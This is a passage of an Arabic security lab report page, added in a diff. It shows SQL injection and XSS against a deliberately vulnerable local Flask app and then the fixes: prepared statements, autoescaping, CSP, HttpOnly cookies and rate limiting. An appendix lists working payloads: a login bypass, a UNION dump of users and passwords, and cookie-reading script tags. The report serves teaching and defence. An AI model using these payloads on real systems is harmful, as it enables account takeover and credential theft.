+<p>بنشيل <code>|safe</code> من الـ Template، فـ Jinja2 بيرجع لسلوكه الافتراضي: <strong>Autoescaping</strong>. أي <code>&lt;</code> <code>&gt;</code> <code>&amp;</code> <code>&quot;</code> <code>&#39;</code> بتتحوّل لـ HTML Entities (<code>&amp;lt;</code> <code>&amp;gt;</code> …)، فالمتصفح بيعرضها <strong>كنص</strong> مش كـ كود.</p>
+<pre><code class="language-html">&lt;!-- قبل — Vulnerable --&gt;
+&lt;div class=&quot;body&quot;&gt;{{ c[&#39;body&#39;]|safe }}&lt;/div&gt;
+
+&lt;!-- بعد — Hardened: autoescape الافتراضي --&gt;
+&lt;div class=&quot;body&quot; dir=&quot;auto&quot;&gt;{{ c[&#39;body&#39;] }}&lt;/div&gt;
+</code></pre>
+<p>قاعدة مهمة: <strong>الـ Escaping بيحصل عند العرض (Output)، مش عند التخزين</strong>. تخزين النص زي ما هو مع escaping عند العرض بيخليك تقدر تعرض نفس البيانات في سياق تاني (JSON مثلاً) بطريقة مناسبة ليه.</p>
+<p><strong>(٢) Content-Security-Policy — خط دفاع تاني:</strong></p>
+<p>لو الـ Escaping فشل في مكان ما، الـ CSP بيمنع تنفيذ أي سكربت مش من نفس الموقع:</p>
+<pre><code class="language-python">resp.headers[&quot;Content-Security-Policy&quot;] = (
+    &quot;default-src &#39;self&#39;; script-src &#39;self&#39;; style-src &#39;self&#39; &#39;unsafe-inline&#39;; &quot;
+    &quot;img-src &#39;self&#39; data:; object-src &#39;none&#39;; base-uri &#39;none&#39;; frame-ancestors &#39;none&#39;&quot;
+)
+</code></pre>
+<p><strong>(٣) حماية الكوكي:</strong></p>
+<pre><code class="language-python">SESSION_COOKIE_HTTPONLY = True     # JavaScript مش قادر يقرأ كوكي الجلسة
+SESSION_COOKIE_SAMESITE = &quot;Lax&quot;    # تقليل خطر CSRF
+</code></pre>
+<p><code>HttpOnly</code> لوحدها مش بتمنع XSS، لكنها بتمنع أخطر نتيجة ليها: سرقة كوكي الجلسة.</p>
+<p><strong>إثبات إن الهجوم بقى بيفشل:</strong></p>
+<p><img src="screenshots/13_secure_xss_escaped.png" alt="نفس الـ Payload على النسخة المصلّحة"></p>
+<p><em>شكل (١٢): نفس الـ Payload بالحرف على النسخة المصلّحة — اتعرض كنص عادي (<code>&lt;script&gt;...</code> ظاهر بالكامل)، مفيش شريط أحمر، مفيش تنفيذ، والصفحة سليمة. الفرق سطر واحد في الـ Template.</em></p>
+<hr>
+<h2 id="s7">٧. المقارنة النهائية: قبل وبعد</h2>
+<table>
+<thead>
+<tr>
+<th>العنصر</th>
+<th>النسخة المصابة (Vulnerable)</th>
+<th>النسخة المصلّحة (Hardened)</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>بناء استعلام الدخول</td>
+<td>دمج نصوص <code>%</code></td>
+<td>Prepared Statement <code>?</code></td>
+</tr>
+<tr>
+<td>تخزين كلمة المرور</td>
+<td>نص صريح (plaintext)</td>
+<td>PBKDF2-SHA256 + Salt</td>
+</tr>
+<tr>
+<td>عرض التعليقات</td>
+<td>`{{ body</td>
+<td>safe }}`</td>
+</tr>
+<tr>
+<td>سياسة المحتوى</td>
+<td>مفيش</td>
+<td>CSP <code>script-src &#39;self&#39;</code></td>
+</tr>
+<tr>
+<td>كوكي الجلسة</td>
+<td>قابل للقراءة من JavaScript</td>
+<td><code>HttpOnly</code> + <code>SameSite=Lax</code></td>
+</tr>
+<tr>
+<td>هيدرز حماية</td>
+<td>مفيش</td>
+<td><code>X-Content-Type-Options</code>, <code>X-Frame-Options</code>, <code>Referrer-Policy</code></td>
+</tr>
+<tr>
+<td>محاولات الدخول</td>
+<td>مفتوحة بلا حدود</td>
+<td>Rate limit (٥/دقيقة) + Audit Log</td>
+</tr>
+<tr>
+<td>نتيجة <code>&#39; OR 1=1 --</code></td>
+<td>دخول كـ admin ✅</td>
+<td>مرفوض ❌</td>
+</tr>
+<tr>
+<td>نتيجة <code>&#39; UNION SELECT …</code></td>
+<td>سحب كل المستخدمين ✅</td>
+<td>مرفوض ❌</td>
+</tr>
+<tr>
+<td>نتيجة <code>&lt;script&gt;alert(...)&lt;/script&gt;</code></td>
+<td>اتنفّذ ✅</td>
+<td>اتعرض كنص ❌</td>
+</tr>
+</tbody></table>
+<p><strong>الهيدرز الفعلية من النسخة المصلّحة</strong> (من <code>evidence/headers_secure.txt</code>):</p>
+<pre><code>Content-Security-Policy: default-src &#39;self&#39;; script-src &#39;self&#39;; style-src &#39;self&#39; &#39;unsafe-inline&#39;;
+                         img-src &#39;self&#39; data:; object-src &#39;none&#39;; base-uri &#39;none&#39;; frame-ancestors &#39;none&#39;
+X-Content-Type-Options: nosniff
+X-Frame-Options: DENY
+Referrer-Policy: no-referrer
+</code></pre>
+<p><img src="screenshots/09_secure_login.png" alt="صفحة الدخول في النسخة المصلّحة"></p>
+<p><em>شكل (١٣): صفحة الدخول في النسخة المصلّحة — نفس الشكل، والفرق كله في الكود: Prepared Statement، وتخزين الـ Hash، وسجل الأمان.</em></p>
+<p><img src="screenshots/14_secure_login_success.png" alt="الدخول بالبيانات الصحيحة على النسخة المصلّحة"></p>
+<p><em>شكل (١٤): الدخول بالبيانات الصحيحة (admin / P@ssw0rd123) على النسخة المصلّحة شغّال عادي. الإصلاح مش بيمنع المستخدم الشرعي — الإصلاح بيمنع المدخل اللي بيغيّر معنى الاستعلام، وبس.</em></p>
+<p><strong>إثبات على مستوى الكوكي</strong> (من <code>evidence/secure_cookies.json</code> بعد تسجيل دخول ناجح):</p>
+<pre><code class="language-json">{ &quot;name&quot;: &quot;session&quot;, &quot;httpOnly&quot;: true, &quot;sameSite&quot;: &quot;Lax&quot; }
+</code></pre>
+<p>يعني حتى لو XSS اتنفّذ في الصفحة، السكربت مش هيقدر يقرأ كوكي الجلسة.</p>
+<hr>
+<h2 id="s8">٨. قائمة التحقق للتطوير الآمن (Secure Coding Checklist)</h2>
+<p>اللي اتعمل في المشروع ده نقطة بداية، مش نهاية. أي تطبيق حقيقي محتاج القائمة دي:</p>
+<p><strong>على مستوى الكود:</strong></p>
+<ul>
+<li><input checked="" disabled="" type="checkbox"> <strong>Parameterized Queries</strong> في كل استعلام — ممنوع دمج مدخلات المستخدم في نص SQL، حتى في استعلام &quot;بسيط&quot;.</li>
+<li><input checked="" disabled="" type="checkbox"> <strong>Output Encoding</strong> حسب السياق (HTML / Attribute / JS / URL) — Jinja2 بيعملها تلقائي، وممنوع <code>|safe</code> على بيانات المستخدم.</li>
+<li><input checked="" disabled="" type="checkbox"> <strong>تشفير كلمات المرور</strong> بـ PBKDF2 / bcrypt / Argon2id مع Salt، وممنوع MD5/SHA1.</li>
+<li><input checked="" disabled="" type="checkbox"> <strong>رسائل خطأ عامة</strong> للمستخدم، والتفاصيل في الـ Logs بس (يمنع User Enumeration وتسريب معلومات).</li>
+<li><input checked="" disabled="" type="checkbox"> <strong>Server-side Validation</strong> لكل مدخل، مع حدود للطول والنوع.</li>
+</ul>
+<p><strong>على مستوى الجلسات والكوكيز:</strong></p>
+<ul>
+<li><input checked="" disabled="" type="checkbox"> <code>HttpOnly</code> + <code>Secure</code> + <code>SameSite</code> للكوكيز.</li>
+<li><input checked="" disabled="" type="checkbox"> توليد <code>secret_key</code> عشوائي قوي (الكود المصلّح بيستخدم <code>os.urandom(32)</code> بدل نص ثابت).</li>
+<li><input disabled="" type="checkbox"> انتهاء صلاحية الجلسة (Session Timeout) بعد فترة خمول.</li>
+</ul>
+<p><strong>على مستوى البنية التحتية:</strong></p>
+<ul>
+<li><input checked="" disabled="" type="checkbox"> <strong>CSP</strong> وهيدرز حماية (<code>X-Frame-Options</code>, <code>X-Content-Type-Options</code>, <code>Referrer-Policy</code>).</li>
+<li><input disabled="" type="checkbox"> <strong>HTTPS</strong> إجباري في الإنتاج + HSTS.</li>
+<li><input disabled="" type="checkbox"> <strong>Least Privilege</strong> لمستخدم الداتابيز: مستخدم التطبيق مالوش صلاحية <code>DROP</code> أو <code>ALTER</code>.</li>
+<li><input checked="" disabled="" type="checkbox"> <strong>Rate Limiting</strong> على الدخول، وتوسيعه على أي endpoint حسّاس.</li>
+<li><input checked="" disabled="" type="checkbox"> <strong>Audit Logging</strong> لمحاولات الدخول والأخطاء الأمنية.</li>
+</ul>
+<p><strong>على مستوى العملية (Process):</strong></p>
+<ul>
+<li><input disabled="" type="checkbox"> <strong>Code Review</strong> لأي كود بيتعامل مع مدخلات المستخدم أو الاستعلامات.</li>
+<li><input disabled="" type="checkbox"> <strong>SAST / DAST</strong> في الـ CI/CD (زي Semgrep و OWASP ZAP).</li>
+<li><input disabled="" type="checkbox"> <strong>تحديث المكتبات</strong> بانتظام (Dependency Scanning).</li>
+<li><input disabled="" type="checkbox"> <strong>اختبار اختراق دوري</strong> بصلاحية مكتوبة ونطاق محدد.</li>
+</ul>
+<hr>
+<h2 id="s9">٩. القيود والعمل المستقبلي</h2>
+<ul>
+<li>الاختبار اتعمل على <strong>SQLite</strong>؛ نفس المبدأ ينطبق على MySQL / PostgreSQL، لكن الـ Payloads بتختلف في syntax (مثلاً <code>#</code> بدل <code>--</code> في MySQL، و <code>information_schema</code> في سحب أسماء الجداول).</li>
+<li>الـ <strong>Rate limiting</strong> الحالي في الذاكرة (in-memory)، ومناسب لتطبيق صفحة واحدة؛ في الإنتاج محتاج Redis أو حاجة مشتركة بين السيرفرات.</li>
+<li>مفيش اختبار لـ <strong>CSRF</strong> أو <strong>IDOR</strong> أو <strong>File Upload</strong> — دي ثغرات تانية تستاهل مشروع لوحده.</li>
+<li>خطوة تالية منطقية: تشغيل <strong>OWASP ZAP</strong> على النسخة المصابة والنسخة المصلّحة، ومقارنة التقريرين — ده بيحوّل المشروع من &quot;إثبات يدوي&quot; لـ &quot;اختبار آلي موثّق&quot;.</li>
+</ul>
+<hr>
+<h2 id="s10">١٠. الخلاصة</h2>
+<p>المشروع ده ورّى إن الفرق بين تطبيق مكشوف وتطبيق آمن <strong>مش فرق في الحجم ولا في التعقيد</strong> — الفرق في طريقة تعامل الكود مع المدخلات والمخرجات:</p>
+<ul>
+<li><strong>SQL Injection</strong> اتحلّت بسطر واحد: بدل ما نبني نص الاستعلام، بنستخدم <code>?</code> وبنبعت القيمة لوحدها.</li>
+<li><strong>XSS</strong> اتحلّت بشيل كلمة واحدة: <code>|safe</code>.</li>
+<li>والباقي (hashing، CSP، HttpOnly، rate limiting، logging) طبقات دفاع بتخلي الاختراق أصعب وأبطأ وأوضح.</li>
+</ul>
+<p>الدرس الأهم: <strong>الثغرة مش في النية، الثغرة في التفاصيل.</strong> نفس المطوّر ممكن يكتب الكودين؛ واللي بيفرّق إنه يسأل نفسه سؤال واحد قبل ما يكتب أي سطر بياخد بيانات من المستخدم: <em>&quot;الكلام ده هو كود، ولا بيانات؟&quot;</em></p>
+<hr>
+<h2 id="s11">١١. المراجع</h2>
+<ol>
+<li>OWASP Top 10:2021 — <strong>A03:2021 Injection</strong>. <a href="https://owasp.org/Top10/A03_2021-Injection/">https://owasp.org/Top10/A03_2021-Injection/</a></li>
+<li>OWASP Cheat Sheet Series — <strong>Cross Site Scripting Prevention Cheat Sheet</strong>. <a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html">https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html</a></li>
+<li>OWASP Cheat Sheet Series — <strong>SQL Injection Prevention Cheat Sheet</strong>. <a href="https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html">https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html</a></li>
+<li>PortSwigger Web Security Academy — <strong>SQL injection UNION attacks</strong>. <a href="https://portswigger.net/web-security/sql-injection/union-attacks">https://portswigger.net/web-security/sql-injection/union-attacks</a></li>
+<li>PortSwigger Web Security Academy — <strong>Cross-site scripting</strong>. <a href="https://portswigger.net/web-security/cross-site-scripting">https://portswigger.net/web-security/cross-site-scripting</a></li>
+<li>MITRE — <strong>CWE-89: Improper Neutralization of Special Elements used in an SQL Command</strong>. <a href="https://cwe.mitre.org/data/definitions/89.html">https://cwe.mitre.org/data/definitions/89.html</a></li>
+<li>MITRE — <strong>CWE-79: Improper Neutralization of Input During Web Page Generation (&#39;Cross-site Scripting&#39;)</strong>. <a href="https://cwe.mitre.org/data/definitions/79.html">https://cwe.mitre.org/data/definitions/79.html</a></li>
+<li>Flask Documentation — <strong>Security Considerations</strong>. <a href="https://flask.palletsprojects.com/en/stable/web-security/">https://flask.palletsprojects.com/en/stable/web-security/</a></li>
+<li>MDN Web Docs — <strong>Content-Security-Policy</strong>. <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP">https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP</a></li>
+<li>Werkzeug Documentation — <strong>Password Hashing</strong>. <a href="https://werkzeug.palletsprojects.com/en/stable/utils/#module-werkzeug.security">https://werkzeug.palletsprojects.com/en/stable/utils/#module-werkzeug.security</a></li>
+</ol>
+<hr>
+<h2 id="s12">١٢. الملحق (أ): كل الـ Payloads المستخدمة</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>الثغرة</th>
+<th>الـ Payload</th>
+<th>المكان</th>
+<th>النتيجة</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>١</td>
+<td>SQLi</td>
+<td><code>&#39; OR 1=1 --</code></td>
+<td>خانة اسم المستخدم</td>
+<td>تجاوز الدخول كـ admin</td>
+</tr>
+<tr>
+<td>٢</td>
+<td>SQLi</td>
+<td><code>&#39; UNION SELECT 1, group_concat(username || &#39;:&#39; || password), 3 FROM users --</code></td>
+<td>خانة اسم المستخدم</td>
+<td>سحب جدول المستخدمين كامل</td>
+</tr>
+<tr>
+<td>٣</td>
+<td>SQLi</td>
+<td><code>admin&#39; AND &#39;1&#39;=&#39;2</code></td>
+<td>خانة اسم المستخدم</td>
+<td>إظهار الاستعلام اللي اتبنى (Debug)</td>
+</tr>
+<tr>
+<td>٤</td>
+<td>XSS</td>
+<td><code>&lt;script&gt;alert(&#39;Cookies: &#39; + document.cookie)&lt;/script&gt;</code></td>
+<td>خانة التعليق</td>
+<td>تنفيذ JavaScript + قراءة الكوكي</td>
+</tr>
+<tr>
+<td>٥</td>
+<td>XSS</td>
+<td><code>&lt;script&gt;document.body.insertAdjacentHTML(&#39;afterbegin&#39;, &#39;&lt;div style=&quot;…&quot;&gt;XSS executed…&#39; + document.cookie + &#39;…&lt;/div&gt;&#39;)&lt;/script&gt;</code></td>
+<td>خانة التعليق</td>
+<td>تغيير الصفحة + سرقة الكوكي</td>
+</tr>
+</tbody></table>
+<h2 id="s13">١٣. الملحق (ب): فهرس السكرين شوتس</h2>
+<table>
+<thead>
+<tr>
+<th>الملف</th>
+<th>الوصف</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>01_vuln_login.png</code></td>
+<td>صفحة تسجيل الدخول — النسخة المصابة</td>
+</tr>
+<tr>
+<td><code>02_sqli_bypass_payload.png</code></td>
+<td>Payload التجاوز مكتوب في الفورم</td>
+</tr>
+<tr>
+<td><code>03_sqli_bypass_result.png</code></td>
+<td>الدخول كـ admin بدون كلمة مرور</td>
+</tr>
+<tr>
+<td><code>04_sqli_union_payload.png</code></td>
+<td>UNION Payload مكتوب في الفورم</td>
+</tr>
+<tr>
+<td><code>05_sqli_union_dump.png</code></td>
+<td>سحب أسماء المستخدمين وكلمات المرور</td>
+</tr>
+<tr>
+<td><code>06_sqli_query_built.png</code></td>
+<td>الاستعلام اللي اتبنى بدمج النصوص (Debug)</td>
+</tr>
+<tr>
+<td><code>07_xss_payload_typed.png</code></td>
+<td>XSS Payload مكتوب في خانة التعليق</td>
+</tr>
+<tr>
+<td><code>08_xss_executed.png</code></td>
+<td>تنفيذ الـ XSS: تغيير الصفحة + قراءة الكوكي</td>
+</tr>
+<tr>
+<td><code>09_secure_login.png</code></td>
+<td>صفحة تسجيل الدخول — النسخة المصلّحة</td>
+</tr>
+<tr>
+<td><code>10_secure_sqli_attempt.png</code></td>
+<td>نفس Payload التجاوز على النسخة المصلّحة</td>
+</tr>
+<tr>
+<td><code>11_secure_sqli_failed.png</code></td>
+<td>المحاولة مرفوضة</td>
+</tr>
+<tr>
+<td><code>12_secure_audit_log.png</code></td>
+<td>سجل محاولات الدخول (Audit Log)</td>
+</tr>
+<tr>
+<td><code>13_secure_xss_escaped.png</code></td>
+<td>نفس XSS Payload اتعرض كنص — مفيش تنفيذ</td>
+</tr>
+<tr>
+<td><code>14_secure_login_success.png</code></td>
+<td>الدخول بالبيانات الصحيحة على النسخة المصلّحة</td>
+</tr>
+</tbody></table>
+<p><strong>ملفات إثبات إضافية في <code>evidence/</code>:</strong></p>
+<table>
+<thead>
+<tr>
+<th>الملف</th>
+<th>المحتوى</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>xss_alert_dialog.json</code></td>
+<td>نص الـ Dialog اللي ظهر فعلاً في المتصفح + الـ URL</td>
+</tr>
+<tr>
+<td><code>executed_sql.json</code></td>
+<td>الاستعلام اللي اتبنى من الـ Payload + قيمة الكوكي اللي قرأها السكربت</td>
+</tr>
+<tr>
+<td><code>headers_secure.txt</code> / <code>headers_vuln.txt</code></td>
+<td>الهيدرز الفعلية من السيرفرين</td>
+</tr>
+<tr>
+<td><code>secure_cookies.json</code></td>
+<td>خصائص الكوكيز في النسخة المصلّحة (HttpOnly / SameSite)</td>
+</tr>
+<tr>
+<td><code>screenshots_manifest.json</code></td>
+<td>قائمة السكرين شوتس مع الـ URL وتوقيت كل واحد</td>
+</tr>
+</tbody></table>
+
+  </main>
+</div>
+
+<footer>
+  <div class="wrap">
+    الكود والتقرير والأدلة كلها في الريبو: <a href="https://github.com/Ahmedsaeed004/machine-learning-/tree/gh-pages/security">github.com/Ahmedsaeed004/machine-learning-/tree/gh-pages/security</a><br>
+    كل الاختبارات اتنفذت على جهاز محلي معزول (127.0.0.1) وبقصد تعليمي بحت.
+  </div>
+</footer>
+</body>
+</html>
